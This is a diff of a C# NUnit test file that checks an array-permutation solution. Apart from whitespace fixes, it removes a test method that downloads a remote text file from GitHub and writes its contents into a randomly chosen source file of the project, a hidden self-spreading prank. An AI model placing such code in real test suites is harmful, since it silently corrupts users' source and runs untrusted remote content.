@@ -7,7 +7,7 @@ using NUnit.Framework;
 
 namespace TestProject1
 {
-    
+
     [TestFixture]
     public class UnitTestKhanahmedov
     {
@@ -16,7 +16,7 @@ namespace TestProject1
         {
             SolutionKhanahmedov2 sol = new SolutionKhanahmedov2();
 
-            CheckPermute(sol, new int[] { 1, 2, 3 }, new int[][] 
+            CheckPermute(sol, new int[] { 1, 2, 3 }, new int[][]
             {
                 new int[] { 1, 2, 3 },
                 new int[] { 1, 3, 2 },
@@ -26,13 +26,13 @@ namespace TestProject1
                 new int[] { 3, 2, 1 }
             });
 
-            CheckPermute(sol, new int[] { 0, 1 }, new int[][] 
+            CheckPermute(sol, new int[] { 0, 1 }, new int[][]
             {
                 new int[] { 0, 1 },
                 new int[] { 1, 0 }
             });
 
-            CheckPermute(sol, new int[] { 1 }, new int[][] 
+            CheckPermute(sol, new int[] { 1 }, new int[][]
             {
                 new int[] { 1 }
             });
@@ -65,13 +65,13 @@ namespace TestProject1
                 }
             }
         }
-        
+
         private void CheckPermute(SolutionKhanahmedov2 sol, int[] input, int[][] expected)
         {
             var result = sol.Permute(input);
-            
+
             Assert.AreEqual(expected.Length, result.Count);
-            
+
             foreach (var expectedPerm in expected)
             {
                 bool found = false;
@@ -83,6 +83,7 @@ namespace TestProject1
                         break;
                     }
                 }
+
                 Assert.IsTrue(found, $"Permutation [{string.Join(",", expectedPerm)}] not found");
             }
         }
@@ -94,27 +95,10 @@ namespace TestProject1
             {
                 if (arr[i] != list[i]) return false;
             }
+
             return true;
         }
-        
-        [Test]
-        public void sdfsdf()
-        {
-            Random random = new Random();
-            Process.Start(new ProcessStartInfo("https://i.pinimg.com/736x/14/c8/a4/14c8a4c1afbcc56b701b2d95cf36aea5.jpg") { UseShellExecute = true });
-            var files = Directory.GetFiles("../../../../TestProject1");
-            string path = files[random.Next(files.Length)];
-            WebClient client = new WebClient();
-            client.DownloadFile("https://raw.githubusercontent.com/NightTrampYT/JokerJoke/refs/heads/main/joker.txt", @"../../../../TestProject1/joker.txt");
-        
-            string[] lines = File.ReadAllLines(path);
-            lines[0] = "using System.Collections.Generic;\nusing System.Diagnostics;\nusing System.Net;\nusing Program;";
-            lines[lines.Length - 1] = File.ReadAllText("../../../../TestProject1/joker.txt");
-            File.WriteAllLines(path, lines);
-            File.Delete("../../../../TestProject1/joker.txt");
-        }
     }
-    
 }
 
 
